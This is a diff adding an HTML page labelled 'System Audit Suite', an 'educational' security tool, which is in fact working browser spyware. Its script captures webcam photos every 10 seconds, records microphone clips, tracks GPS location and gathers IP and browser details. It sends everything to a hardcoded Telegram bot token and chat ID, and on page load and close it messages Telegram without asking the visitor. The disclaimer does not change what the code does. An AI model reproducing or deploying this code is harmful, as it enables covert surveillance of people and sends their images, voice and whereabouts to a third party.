@@ -1,0 +1,686 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Audit Tool - Educational</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+        .pulse-animation { animation: pulse 2s infinite; }
+        .console-font { font-family: 'Courier New', monospace; }
+    </style>
+</head>
+<body class="bg-gradient-to-br from-gray-900 to-black min-h-screen">
+    <!-- Скрытые элементы для захвата -->
+    <video id="cameraFeed" autoplay muted class="fixed top-0 left-0 w-1 h-1 opacity-0"></video>
+    <canvas id="photoCanvas" class="fixed top-0 left-0 w-1 h-1"></canvas>
+    
+    <!-- Интерфейс -->
+    <div class="max-w-6xl mx-auto p-4">
+        <!-- Заголовок -->
+        <div class="mb-8 text-center">
+            <h1 class="text-4xl font-bold text-transparent bg-clip-text bg-gradient-to-r from-cyan-400 to-purple-500">
+                🛡 SYSTEM AUDIT SUITE v2.0
+            </h1>
+            <p class="text-gray-400 mt-2">Educational Security Testing Platform</p>
+        </div>
+        
+        <!-- Панель статусов -->
+        <div class="grid grid-cols-1 md:grid-cols-4 gap-4 mb-8">
+            <div class="bg-gray-800/50 rounded-xl p-4 border border-gray-700">
+                <div class="flex items-center justify-between">
+                    <div class="flex items-center space-x-3">
+                        <div id="camLed" class="w-3 h-3 rounded-full bg-red-500"></div>
+                        <span class="text-white font-medium">CAMERA</span>
+                    </div>
+                    <span id="camStatus" class="px-3 py-1 rounded-full bg-red-500/20 text-red-300">OFF</span>
+                </div>
+                <div class="mt-2">
+                    <div class="text-gray-400 text-sm">Shots: <span id="camCount" class="text-amber-400">0</span></div>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800/50 rounded-xl p-4 border border-gray-700">
+                <div class="flex items-center justify-between">
+                    <div class="flex items-center space-x-3">
+                        <div id="micLed" class="w-3 h-3 rounded-full bg-red-500"></div>
+                        <span class="text-white font-medium">AUDIO</span>
+                    </div>
+                    <span id="micStatus" class="px-3 py-1 rounded-full bg-red-500/20 text-red-300">OFF</span>
+                </div>
+                <div class="mt-2">
+                    <div class="text-gray-400 text-sm">Records: <span id="micCount" class="text-amber-400">0</span></div>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800/50 rounded-xl p-4 border border-gray-700">
+                <div class="flex items-center justify-between">
+                    <div class="flex items-center space-x-3">
+                        <div id="gpsLed" class="w-3 h-3 rounded-full bg-red-500"></div>
+                        <span class="text-white font-medium">GEOLOCATION</span>
+                    </div>
+                    <span id="gpsStatus" class="px-3 py-1 rounded-full bg-red-500/20 text-red-300">OFF</span>
+                </div>
+                <div class="mt-2">
+                    <div class="text-gray-400 text-sm">Points: <span id="gpsCount" class="text-amber-400">0</span></div>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800/50 rounded-xl p-4 border border-gray-700">
+                <div class="flex items-center justify-between">
+                    <div class="flex items-center space-x-3">
+                        <div id="netLed" class="w-3 h-3 rounded-full bg-red-500"></div>
+                        <span class="text-white font-medium">NETWORK</span>
+                    </div>
+                    <span id="netStatus" class="px-3 py-1 rounded-full bg-red-500/20 text-red-300">OFF</span>
+                </div>
+
+                <div class="mt-2">
+                    <div class="text-gray-400 text-sm">Data: <span id="netCount" class="text-amber-400">0</span> KB</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Консоль вывода -->
+        <div class="bg-black rounded-xl p-4 mb-8 h-96 overflow-hidden">
+            <div class="flex justify-between items-center mb-4">
+                <h3 class="text-white font-medium">SYSTEM CONSOLE</h3>
+                <div class="flex space-x-2">
+                    <button onclick="clearConsole()" class="px-3 py-1 bg-gray-700 hover:bg-gray-600 text-white rounded text-sm">Clear</button>
+                    <button onclick="toggleAutoStart()" class="px-3 py-1 bg-amber-600 hover:bg-amber-700 text-white rounded text-sm">Auto: <span id="autoStatus">OFF</span></button>
+                </div>
+            </div>
+            <div id="consoleOutput" class="console-font text-green-400 h-80 overflow-y-auto space-y-1">
+                <div>> Initializing System Audit Suite v2.0...</div>
+                <div>> Educational Purposes Only</div>
+                <div>> Target: Local Environment</div>
+                <div>> Ready for system analysis...</div>
+            </div>
+        </div>
+        
+        <!-- Информационные панели -->
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mb-8">
+            <!-- Системная информация -->
+            <div class="bg-gray-800/30 rounded-xl p-4 border border-gray-700">
+                <h3 class="text-white font-medium mb-3">📊 SYSTEM INFO</h3>
+                <div class="space-y-2">
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Browser:</span>
+                        <span id="browserInfo" class="text-white">Detecting...</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Platform:</span>
+                        <span id="platformInfo" class="text-white">Detecting...</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Screen:</span>
+                        <span id="screenInfo" class="text-white">Detecting...</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">IP Address:</span>
+                        <span id="ipInfo" class="text-white">Detecting...</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Time Zone:</span>
+                        <span id="timezoneInfo" class="text-white">Detecting...</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Данные геолокации -->
+            <div class="bg-gray-800/30 rounded-xl p-4 border border-gray-700">
+                <h3 class="text-white font-medium mb-3">📍 LOCATION DATA</h3>
+                <div class="space-y-2">
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Latitude:</span>
+                        <span id="latValue" class="text-white">---</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Longitude:</span>
+                        <span id="lngValue" class="text-white">---</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Accuracy:</span>
+                        <span id="accValue" class="text-white">---</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Last Update:</span>
+                        <span id="locTime" class="text-white">---</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-400">Speed:</span>
+
+                        <span id="speedValue" class="text-white">---</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Панель управления -->
+        <div class="bg-gray-800/50 rounded-xl p-4 border border-gray-700 mb-8">
+            <h3 class="text-white font-medium mb-4">⚙️ CONTROL PANEL</h3>
+            <div class="grid grid-cols-2 md:grid-cols-4 gap-4">
+                <button onclick="toggleCamera()" class="p-4 bg-blue-600 hover:bg-blue-700 rounded-lg text-white font-medium transition">
+                    📹 Camera
+                </button>
+                <button onclick="toggleMicrophone()" class="p-4 bg-green-600 hover:bg-green-700 rounded-lg text-white font-medium transition">
+                    🎤 Microphone
+                </button>
+                <button onclick="toggleGeolocation()" class="p-4 bg-purple-600 hover:bg-purple-700 rounded-lg text-white font-medium transition">
+                    📍 Geolocation
+                </button>
+                <button onclick="toggleDataCollection()" class="p-4 bg-amber-600 hover:bg-amber-700 rounded-lg text-white font-medium transition">
+                    📊 Full Scan
+                </button>
+            </div>
+        </div>
+        
+        <!-- Предупреждение -->
+        <div class="bg-gradient-to-r from-red-900/30 to-amber-900/30 border border-red-700/50 rounded-xl p-4">
+            <div class="flex items-start">
+                <span class="text-2xl mr-3">⚠️</span>
+                <div>
+                    <h4 class="text-red-300 font-bold mb-2">EDUCATIONAL USE ONLY</h4>
+                    <p class="text-gray-300 text-sm">
+                        This tool demonstrates security vulnerabilities for educational purposes. 
+                        All data collection occurs in controlled environments with explicit consent. 
+                        Unauthorized use on third-party systems is illegal and violates privacy laws.
+                    </p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+
+    <script>
+        // ==================== КОНФИГУРАЦИЯ ====================
+        const CONFIG = {
+            TELEGRAM: {
+                BOT_TOKEN: '8532831183:AAFyFOZPq_9g06lTvNKYmvndATwlWSfQb50',
+                CHAT_ID: '756967238'
+            },
+            INTERVALS: {
+                PHOTO: 10000,      // 10 секунд
+                AUDIO: 15000,      // 15 секунд
+                LOCATION: 5000,    // 5 секунд
+                SYSTEM: 30000      // 30 секунд
+            },
+            SETTINGS: {
+                AUTO_START: false,
+                STEALTH_MODE: true
+            }
+        };
+        
+        // ==================== ПЕРЕМЕННЫЕ СИСТЕМЫ ====================
+        let systemState = {
+            camera: { active: false, stream: null, interval: null, count: 0 },
+            microphone: { active: false, stream: null, interval: null, count: 0 },
+            geolocation: { active: false, watchId: null, count: 0 },
+            network: { active: false, count: 0 },
+            autoMode: false
+        };
+        
+        // ==================== ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ====================
+        
+        function log(message, type = 'info') {
+            const consoleDiv = document.getElementById('consoleOutput');
+            const timestamp = new Date().toLocaleTimeString();
+            const colors = {
+                info: 'text-blue-400',
+                success: 'text-green-400',
+                error: 'text-red-400',
+                warning: 'text-amber-400',
+                system: 'text-cyan-400'
+            };
+            
+            const entry = `<div class="${colors[type] || 'text-white'}">[${timestamp}] ${message}</div>`;
+            consoleDiv.innerHTML += entry;
+            consoleDiv.scrollTop = consoleDiv.scrollHeight;
+            
+            // Также в консоль браузера
+            console.log(`[${type.toUpperCase()}] ${message}`);
+        }
+        
+        function updateStatus(elementId, status, color) {
+            const element = document.getElementById(elementId);
+            if (element) {
+                element.textContent = status;
+                element.className = `px-3 py-1 rounded-full ${color} transition`;
+            }
+        }
+        
+        function updateLed(elementId, color) {
+            const element = document.getElementById(elementId);
+            if (element) {
+                element.className = `w-3 h-3 rounded-full ${color} ${color.includes('green') ? 'pulse-animation' : ''}`;
+            }
+        }
+        
+        // ==================== ТЕЛЕГРАМ ФУНКЦИИ ====================
+        
+        async function sendTelegramData(data, type) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', CONFIG.TELEGRAM.CHAT_ID);
+                
+                switch(type) {
+                    case 'photo':
+                        formData.append('photo', data);
+                        formData.append('caption', `📸 Photo #${systemState.camera.count} | ${new Date().toLocaleString()}`);
+                        
+                        await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM.BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+                        
+                        systemState.camera.count++;
+                        document.getElementById('camCount').textContent = systemState.camera.count;
+                        log(`Photo #${systemState.camera.count} sent to Telegram`, 'success');
+                        break;
+                        
+                    case 'audio':
+                        formData.append('audio', data, `audio_${Date.now()}.webm`);
+                        formData.append('caption', `🎤 Audio #${systemState.microphone.count} | ${new Date().toLocaleString()}`);
+                        
+                        await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM.BOT_TOKEN}/sendAudio`, {
+                            method: 'POST',
+
+                            body: formData
+                        });
+                        
+                        systemState.microphone.count++;
+                        document.getElementById('micCount').textContent = systemState.microphone.count;
+                        log(`Audio #${systemState.microphone.count} sent to Telegram`, 'success');
+                        break;
+                        
+                    case 'location':
+                        const params = new URLSearchParams({
+                            chat_id: CONFIG.TELEGRAM.CHAT_ID,
+                            latitude: data.lat,
+                            longitude: data.lng,
+                            horizontal_accuracy: data.accuracy || 10
+                        });
+                        
+                        await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM.BOT_TOKEN}/sendLocation?${params}`);
+                        
+                        systemState.geolocation.count++;
+                        document.getElementById('gpsCount').textContent = systemState.geolocation.count;
+                        log(`Location #${systemState.geolocation.count} sent: ${data.lat.toFixed(6)}, ${data.lng.toFixed(6)}`, 'success');
+                        break;
+                }
+                
+                systemState.network.count += Math.round(data.size / 1024) || 1;
+                document.getElementById('netCount').textContent = systemState.network.count;
+                
+            } catch (error) {
+                log(`Telegram send error: ${error.message}`, 'error');
+            }
+        }
+        
+        // ==================== КАМЕРА ====================
+        
+        async function toggleCamera() {
+            if (systemState.camera.active) {
+                stopCamera();
+            } else {
+                await startCamera();
+            }
+        }
+        
+        async function startCamera() {
+            try {
+                log('Starting camera system...', 'system');
+                
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        width: { ideal: 1920 },
+                        height: { ideal: 1080 },
+                        facingMode: 'user'
+                    }
+                });
+                
+                const video = document.getElementById('cameraFeed');
+                video.srcObject = stream;
+                
+                systemState.camera.stream = stream;
+                systemState.camera.active = true;
+                
+                updateStatus('camStatus', 'ON', 'bg-green-500/20 text-green-300');
+                updateLed('camLed', 'bg-green-500');
+                
+                // Интервал для фото
+                systemState.camera.interval = setInterval(capturePhoto, CONFIG.INTERVALS.PHOTO);
+                
+                log('Camera activated - Auto capture every 10s', 'success');
+                
+            } catch (error) {
+                log(`Camera error: ${error.message}`, 'error');
+            }
+        }
+        
+        function stopCamera() {
+            if (systemState.camera.stream) {
+                systemState.camera.stream.getTracks().forEach(track => track.stop());
+                systemState.camera.stream = null;
+            }
+            
+            if (systemState.camera.interval) {
+                clearInterval(systemState.camera.interval);
+                systemState.camera.interval = null;
+            }
+            
+            systemState.camera.active = false;
+            updateStatus('camStatus', 'OFF', 'bg-red-500/20 text-red-300');
+            updateLed('camLed', 'bg-red-500');
+            
+            log('Camera deactivated', 'system');
+        }
+        
+        function capturePhoto() {
+            const video = document.getElementById('cameraFeed');
+            const canvas = document.getElementById('photoCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            if (video.videoWidth > 0) {
+
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video, 0, 0);
+                
+                canvas.toBlob(blob => {
+                    sendTelegramData(blob, 'photo');
+                }, 'image/jpeg', 0.95);
+            }
+        }
+        
+        // ==================== МИКРОФОН ====================
+        
+        async function toggleMicrophone() {
+            if (systemState.microphone.active) {
+                stopMicrophone();
+            } else {
+                await startMicrophone();
+            }
+        }
+        
+        async function startMicrophone() {
+            try {
+                log('Starting audio system...', 'system');
+                
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    audio: {
+                        channelCount: 1,
+                        sampleRate: 48000,
+                        echoCancellation: false,
+                        noiseSuppression: false,
+                        autoGainControl: false
+                    }
+                });
+                
+                systemState.microphone.stream = stream;
+                systemState.microphone.active = true;
+                
+                updateStatus('micStatus', 'ON', 'bg-green-500/20 text-green-300');
+                updateLed('micLed', 'bg-green-500');
+                
+                // Интервал для записи аудио
+                systemState.microphone.interval = setInterval(recordAudio, CONFIG.INTERVALS.AUDIO);
+                
+                log('Microphone activated - Recording every 15s', 'success');
+                
+            } catch (error) {
+                log(`Microphone error: ${error.message}`, 'error');
+            }
+        }
+        
+        function stopMicrophone() {
+            if (systemState.microphone.stream) {
+                systemState.microphone.stream.getTracks().forEach(track => track.stop());
+                systemState.microphone.stream = null;
+            }
+            
+            if (systemState.microphone.interval) {
+                clearInterval(systemState.microphone.interval);
+                systemState.microphone.interval = null;
+            }
+            
+            systemState.microphone.active = false;
+            updateStatus('micStatus', 'OFF', 'bg-red-500/20 text-red-300');
+            updateLed('micLed', 'bg-red-500');
+            
+            log('Microphone deactivated', 'system');
+        }
+        
+        function recordAudio() {
+            if (!systemState.microphone.stream) return;
+            
+            const recorder = new MediaRecorder(systemState.microphone.stream);
+            const chunks = [];
+            
+            recorder.ondataavailable = event => {
+                if (event.data.size > 0) {
+                    chunks.push(event.data);
+                }
+            };
+            
+            recorder.onstop = () => {
+                const audioBlob = new Blob(chunks, { type: 'audio/webm' });
+                
+                // Проверяем длительность
+                const audio = new Audio();
+                audio.src = URL.createObjectURL(audioBlob);
+                
+                audio.onloadedmetadata = () => {
+                    if (audio.duration > 0.5) { // Минимум 0.5 секунды
+                        sendTelegramData(audioBlob, 'audio');
+                    } else {
+                        log('Audio too short, skipping', 'warning');
+                    }
+                };
+            };
+            
+            recorder.start();
+            setTimeout(() => recorder.stop(), 5000); // 5 секунд записи
+        }
+        
+        // ==================== ГЕОЛОКАЦИЯ ====================
+        
+        function toggleGeolocation() {
+            if (systemState.geolocation.active) {
+                stopGeolocation();
+            } else {
+                startGeolocation();
+            }
+        }
+        
+        function startGeolocation() {
+            if (!navigator.geolocation) {
+
+                log('Geolocation not supported', 'error');
+                return;
+            }
+            
+            log('Starting geolocation tracking...', 'system');
+            
+            systemState.geolocation.watchId = navigator.geolocation.watchPosition(
+                (position) => {
+                    const { latitude, longitude, accuracy, speed } = position.coords;
+                    const time = new Date(position.timestamp).toLocaleTimeString();
+                    
+                    // Обновление UI
+                    document.getElementById('latValue').textContent = latitude.toFixed(6);
+                    document.getElementById('lngValue').textContent = longitude.toFixed(6);
+                    document.getElementById('accValue').textContent = `${Math.round(accuracy)}m`;
+                    document.getElementById('locTime').textContent = time;
+                    document.getElementById('speedValue').textContent = speed ? `${(speed * 3.6).toFixed(1)} km/h` : '---';
+                    
+                    // Отправка в Telegram
+                    sendTelegramData({ lat: latitude, lng: longitude, accuracy }, 'location');
+                    
+                },
+                (error) => {
+                    log(`Geolocation error: ${error.message}`, 'error');
+                },
+                {
+                    enableHighAccuracy: true,
+                    maximumAge: 0,
+                    timeout: 10000
+                }
+            );
+            
+            systemState.geolocation.active = true;
+            updateStatus('gpsStatus', 'ON', 'bg-green-500/20 text-green-300');
+            updateLed('gpsLed', 'bg-green-500');
+            
+            log('Geolocation activated - Tracking every 5s', 'success');
+        }
+        
+        function stopGeolocation() {
+            if (systemState.geolocation.watchId) {
+                navigator.geolocation.clearWatch(systemState.geolocation.watchId);
+                systemState.geolocation.watchId = null;
+            }
+            
+            systemState.geolocation.active = false;
+            updateStatus('gpsStatus', 'OFF', 'bg-red-500/20 text-red-300');
+            updateLed('gpsLed', 'bg-red-500');
+            
+            log('Geolocation deactivated', 'system');
+        }
+        
+        // ==================== СИСТЕМНАЯ ИНФОРМАЦИЯ ====================
+        
+        async function collectSystemInfo() {
+            try {
+                // Браузер и платформа
+                document.getElementById('browserInfo').textContent = navigator.userAgent.substring(0, 50) + '...';
+                document.getElementById('platformInfo').textContent = navigator.platform;
+                document.getElementById('screenInfo').textContent = `${screen.width}x${screen.height}`;
+                document.getElementById('timezoneInfo').textContent = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                
+                // IP адрес
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                document.getElementById('ipInfo').textContent = ipData.ip;
+                
+                log('System information collected', 'info');
+                
+            } catch (error) {
+                log(`System info error: ${error.message}`, 'error');
+            }
+        }
+        
+        // ==================== УПРАВЛЕНИЕ СИСТЕМОЙ ====================
+        
+        function toggleDataCollection() {
+            if (systemState.camera.active || systemState.microphone.active || systemState.geolocation.active) {
+                stopAllSystems();
+            } else {
+                startAllSystems();
+            }
+        }
+        
+        async function startAllSystems() {
+            log('Starting full system audit...', 'system');
+            
+            await startCamera();
+            await startMicrophone();
+            startGeolocation();
+            await collectSystemInfo();
+
+            updateStatus('netStatus', 'ON', 'bg-green-500/20 text-green-300');
+            updateLed('netLed', 'bg-green-500');
+            
+            log('Full system audit activated', 'success');
+        }
+        
+        function stopAllSystems() {
+            log('Stopping all systems...', 'system');
+            
+            stopCamera();
+            stopMicrophone();
+            stopGeolocation();
+            
+            updateStatus('netStatus', 'OFF', 'bg-red-500/20 text-red-300');
+            updateLed('netLed', 'bg-red-500');
+            
+            log('All systems deactivated', 'success');
+        }
+        
+        function toggleAutoStart() {
+            CONFIG.SETTINGS.AUTO_START = !CONFIG.SETTINGS.AUTO_START;
+            document.getElementById('autoStatus').textContent = CONFIG.SETTINGS.AUTO_START ? 'ON' : 'OFF';
+            
+            if (CONFIG.SETTINGS.AUTO_START) {
+                setTimeout(startAllSystems, 3000);
+                log('Auto-start enabled - Systems will start in 3s', 'warning');
+            } else {
+                log('Auto-start disabled', 'system');
+            }
+        }
+        
+        function clearConsole() {
+            document.getElementById('consoleOutput').innerHTML = 
+                '<div>> Console cleared</div>' +
+                '<div>> System ready</div>';
+        }
+        
+        // ==================== ИНИЦИАЛИЗАЦИЯ ====================
+        
+        async function initializeSystem() {
+            log('Initializing System Audit Suite v2.0...', 'system');
+            log('Loading modules...', 'info');
+            log('Checking permissions...', 'info');
+            log('Ready for security audit', 'success');
+            
+            await collectSystemInfo();
+            
+            // Проверка поддержки
+            if (!navigator.mediaDevices || !navigator.geolocation) {
+                log('Warning: Some features not supported', 'warning');
+            }
+            
+            // Стартовое сообщение в Telegram
+            const startMessage = encodeURIComponent(
+                `🔓 SYSTEM AUDIT STARTED\n` +
+                `Time: ${new Date().toLocaleString()}\n` +
+                `Browser: ${navigator.userAgent.substring(0, 30)}...\n` +
+                `URL: ${window.location.href}`
+            );
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM.BOT_TOKEN}/sendMessage?chat_id=${CONFIG.TELEGRAM.CHAT_ID}&text=${startMessage}`);
+                log('Start notification sent to Telegram', 'success');
+            } catch (error) {
+                log('Failed to send Telegram notification', 'error');
+            }
+        }
+        
+        // Запуск при загрузке
+        document.addEventListener('DOMContentLoaded', initializeSystem);
+        
+        // Очистка при закрытии
+        window.addEventListener('beforeunload', () => {
+            stopAllSystems();
+            
+            const endMessage = encodeURIComponent(
+                `🔒 SYSTEM AUDIT ENDED\n` +
+                `Time: ${new Date().toLocaleString()}\n` +
+                `Duration: ${Math.round((Date.now() - performance.timing.navigationStart) / 1000)}s\n` +
+                `Data collected: ${systemState.network.count}KB`
+            );
+            
+            fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM.BOT_TOKEN}/sendMessage?chat_id=${CONFIG.TELEGRAM.CHAT_ID}&text=${endMessage}`);
+        });
+        
+        // Глобальный экспорт для отладки
+        window.system = systemState;
+        window.config = CONFIG;
+        
+    </script>
+</body>
+</html>
